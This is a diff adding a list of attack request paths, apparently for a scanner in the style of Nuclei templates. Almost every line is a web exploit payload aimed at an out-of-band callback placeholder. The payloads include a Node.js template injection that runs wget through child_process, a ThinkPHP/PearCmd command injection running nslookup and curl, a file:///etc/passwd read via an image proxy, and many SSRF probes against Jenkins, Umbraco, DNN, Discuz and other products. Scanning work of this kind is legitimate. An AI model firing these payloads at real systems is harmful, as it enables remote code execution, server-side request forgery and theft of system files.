@@ -1,0 +1,22 @@
+/?Express=aaaa&autoEscape=&defaultFilter=e%27);var+require=global.require+%7C%7C+global.process.mainModule.constructor._load;+require(%27child_process%27).exec(%27wget%20http://{{interactsh-url}}%27);//
+/registry/machine?app={{rand_base(5)}}&appType=0&version=0&hostname={{rand_base(5)}}&ip={{interactsh-url}}&port=0
+/v1/avatars/favicon?url=http://{{interactsh-url}}
+/Umbraco/feedproxy.aspx?url=http://{{interactsh-url}}
+/DnnImageHandler.ashx?mode=file&url=http://{{interactsh-url}}
+/composer/send_email?to={{rand_text_alpha(4)}}@{{rand_text_alpha(4)}}&url=http://{{interactsh-url}}
+/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.github.config.GitHubTokenCredentialsCreator/createTokenByPassword?apiUrl=http://{{interactsh-url}}
+/index.php/System/MailConnect/host/{{interactsh-url}}/port/80/secure/
+/forum.php?mod=ajax&action=downremoteimg&message=[img]http://{{interactsh-url}}/test?.jpg[/img]
+/render.html?url=https://oast.live
+/jpeginfo/jpeginfo.php?url={{interactsh-url}}
+/pictureproxy.php?url=file:///etc/passwd
+/pictureproxy.php?url=http://{{interactsh-url}}
+/%5C%5C{{interactsh-url}}/apachehttpd
+/{{basket}}
+{{basket}}
+?access=http://{{interactsh-url}}/&adm=http://{{interactsh-url}}/&admin=http://{{interactsh-url}}/&alter=http://{{interactsh-url}}/&callback=http://{{interactsh-url}}/&cfg=http://{{interactsh-url}}/&clone=http://{{interactsh-url}}/&continue=http://{{interactsh-url}}/&create=http://{{interactsh-url}}/&data=http://{{interactsh-url}}/&dbg=http://{{interactsh-url}}/&debug=http://{{interactsh-url}}/&delete=http://{{interactsh-url}}/&dest=http://{{interactsh-url}}/&dir=http://{{interactsh-url}}/&disable=http://{{interactsh-url}}/&doc=http://{{interactsh-url}}/&document=http://{{interactsh-url}}/&domain=http://{{interactsh-url}}/&edit=http://{{interactsh-url}}/&enable=http://{{interactsh-url}}/&exec=http://{{interactsh-url}}/&execute=http://{{interactsh-url}}/&feed=http://{{interactsh-url}}/&file=http://{{interactsh-url}}/&filename=http://{{interactsh-url}}/&folder=http://{{interactsh-url}}/&grant=http://{{interactsh-url}}/&host=http://{{interactsh-url}}/&html=http://{{interactsh-url}}/&img=http://{{interactsh-url}}/&load=http://{{interactsh-url}}/&make=http://{{interactsh-url}}/&modify=http://{{interactsh-url}}/&navigation=http://{{interactsh-url}}/&next=http://{{interactsh-url}}/&open=http://{{interactsh-url}}/&out=http://{{interactsh-url}}/&page=http://{{interactsh-url}}/&path=http://{{interactsh-url}}/&pg=http://{{interactsh-url}}/&php_path=http://{{interactsh-url}}/&port=http://{{interactsh-url}}/&redirect=http://{{interactsh-url}}/&reference=http://{{interactsh-url}}/&rename=http://{{interactsh-url}}/&reset=http://{{interactsh-url}}/&return=http://{{interactsh-url}}/&root=http://{{interactsh-url}}/&shell=http://{{interactsh-url}}/&show=http://{{interactsh-url}}/&site=http://{{interactsh-url}}/&style=http://{{interactsh-url}}/&test=http://{{interactsh-url}}/&to=http://{{interactsh-url}}/&toggle=http://{{interactsh-url}}/&uri=http://{{interactsh-url}}/&url=http://{{interactsh-url}}/&val=http://{{interactsh-url}}/&validate=http://{{interactsh-url}}/&view=http://{{interactsh-url}}/&window=http://{{interactsh-url}}/
+/index.php?s=index/index/index/think_lang/../../extend/pearcmd/pearcmd/index&cmd=nslookup {{interactsh-url}}|curl {{interactsh-url}}
+/apply/index.php?url=http://{{interactsh-url}}
+/unified-console.html
+/urve/site/login.html?lang=en
+/_internal/redirect.php?url=http://{{interactsh-url}}
